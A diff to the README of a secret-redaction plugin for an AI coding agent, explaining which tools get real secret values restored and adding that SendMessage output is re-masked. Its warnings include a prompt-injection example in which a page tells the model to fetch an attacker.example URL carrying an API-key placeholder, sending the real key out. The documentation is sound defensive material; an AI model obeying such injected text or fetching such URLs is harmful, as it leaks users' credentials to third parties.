@@ -43,7 +43,7 @@ Answer `y` to add the marketplace, then pick a scope.
 
 ## What gets the real values
 
-Every tool, remote ones included: WebFetch, WebSearch, MCP tools. Two fields keep their placeholders, as neither needs a real value: WebFetch's `prompt`, which goes to the model that reads the page, and WebSearch's `query`, which goes to the search provider. The restore is silent on purpose: redact keeps secrets out of the model, not out of your tools, so a command that needs a key gets it without a prompt. That has a price:
+Every tool, remote ones included: WebFetch, WebSearch, MCP tools. Two fields keep their placeholders, as neither needs a real value: WebFetch's `prompt`, which goes to the model that reads the page, and WebSearch's `query`, which goes to the search provider. SendMessage gets them back too, but its message is masked again as it leaves for the other agent or session. The restore is silent on purpose: redact keeps secrets out of the model, not out of your tools, so a command that needs a key gets it without a prompt. That has a price:
 
 - **A placeholder in an outgoing call sends the real value.** One the model echoes into `gh pr create --body`, a commit message or a WebFetch URL goes out as the value itself. To send the placeholder text instead, escape it (`⟦!API_KEY_n⟧`, see [What it refuses](#what-it-refuses)).
 - **A prompt injection can send a value out.** A page or file that tells the model to fetch `https://attacker.example/?k=⟦API_KEY_n⟧` gets the real key sent there. The placeholder keeps a value from the model, not from the services the model calls.
